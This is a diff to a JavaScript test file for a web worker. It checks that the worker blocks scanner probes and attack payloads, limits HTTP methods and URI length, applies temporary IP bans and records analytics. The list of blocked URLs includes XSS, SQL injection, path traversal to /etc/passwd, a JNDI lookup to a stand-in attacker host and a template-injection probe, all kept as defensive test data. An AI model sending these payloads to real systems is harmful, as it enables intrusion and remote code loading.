@@ -294,9 +294,9 @@ test("高置信度扫描与攻击载荷单次 403 拦截，异常方法与超长
     "https://example.com/wp-includes/wlwmanifest.xml",
     "https://example.com/.git/config",
     "https://example.com/search?q=<script>alert(1)</script>",
-    "https://example.com/nodes?id=1%20UNION%20SELECT%201,2,3",
+    "https://example.com/benchmarks?id=1%20UNION%20SELECT%201,2,3",
     "https://example.com/..%2f..%2fetc/passwd",
-    "https://example.com/nodes?q=${jndi:ldap://evil.example/a}",
+    "https://example.com/oracle?q=${jndi:ldap://evil.example/a}",
     "https://example.com/search?q={{''.__class__.__mro__}}",
   ];
   for (const url of maliciousUrls) {
@@ -308,7 +308,7 @@ test("高置信度扫描与攻击载荷单次 403 拦截，异常方法与超长
   }
 
   // Disallowed HTTP method & oversized URI
-  assert.equal((await worker.fetch(new Request("https://example.com/nodes", { method: "DELETE" }), env, dummyCtx)).status, 405);
+  assert.equal((await worker.fetch(new Request("https://example.com/benchmarks", { method: "DELETE" }), env, dummyCtx)).status, 405);
   assert.equal((await worker.fetch(new Request(`https://example.com/search?q=${"a".repeat(2100)}`), env, dummyCtx)).status, 414);
 
   const internalRes = await worker.fetch(
@@ -318,7 +318,7 @@ test("高置信度扫描与攻击载荷单次 403 拦截，异常方法与超长
   );
   assert.equal(internalRes.status, 403);
 
-  for (const path of ["/", "/nodes", "/subscriptions", "/downloads", "/speedtest", "/resources", "/oracle", "/benchmarks"]) {
+  for (const path of ["/", "/subscriptions", "/oracle", "/benchmarks", "/ai", "/status"]) {
     const res = await worker.fetch(
       new Request(`https://example.com${path}`, {
         headers: {
@@ -345,13 +345,13 @@ test("高置信度事件触发临时封禁，另一个来源可浏览，解封�
   const first = { "CF-Connecting-IP": "192.0.2.11" };
   const second = { "CF-Connecting-IP": "192.0.2.12" };
   assert.equal((await send(worker, env, "/.env", undefined, first)).status, 403);
-  assert.equal((await send(worker, env, "/nodes", undefined, first)).status, 403);
-  assert.equal((await send(worker, env, "/nodes", undefined, second)).status, 200);
+  assert.equal((await send(worker, env, "/benchmarks", undefined, first)).status, 403);
+  assert.equal((await send(worker, env, "/benchmarks", undefined, second)).status, 200);
   const auth = await login(worker, env);
   const state = await (await send(worker, env, "/api/admin/security", undefined, auth)).json();
   assert.equal(state.blocks[0].is_active, 1);
   assert.equal((await send(worker, env, "/api/admin/security", { action: "unblock", id: state.blocks[0].id }, auth)).status, 200);
-  assert.equal((await send(worker, env, "/nodes", undefined, first)).status, 200);
+  assert.equal((await send(worker, env, "/benchmarks", undefined, first)).status, 200);
 });
 
 test("匿名统计入库后可核对趋势、出入口、停留与主动互动", async (context) => {
@@ -361,8 +361,8 @@ test("匿名统计入库后可核对趋势、出入口、停留与主动互动",
   const sessionId = crypto.randomUUID();
   const base = { visitorId, sessionId };
   for (const event of [
-    { event: "page_view", path: "/nodes" },
-    { event: "active_time", path: "/nodes", activeSeconds: 24 },
+    { event: "page_view", path: "/oracle" },
+    { event: "active_time", path: "/oracle", activeSeconds: 24 },
     { event: "page_view", path: "/benchmarks" },
     { event: "ranking_expand", path: "/benchmarks", targetRef: "top20" },
   ]) {
@@ -373,7 +373,7 @@ test("匿名统计入库后可核对趋势、出入口、停留与主动互动",
   assert.equal(report.daily[0].visitors, 1);
   assert.equal(report.overview.pageViews, 2);
   assert.equal(report.overview.medianActiveSeconds, 24);
-  assert.deepEqual(report.entries, [{ name: "/nodes", count: 1 }]);
+  assert.deepEqual(report.entries, [{ name: "/oracle", count: 1 }]);
   assert.deepEqual(report.exits, [{ name: "/benchmarks", count: 1 }]);
   assert.deepEqual(report.interactions, [{ name: "ranking_expand", count: 1 }]);
   const raw = await env.DB.prepare("SELECT daily_visitor_hash, session_id, target_ref FROM analytics_events WHERE event_type = 'ranking_expand'").first();
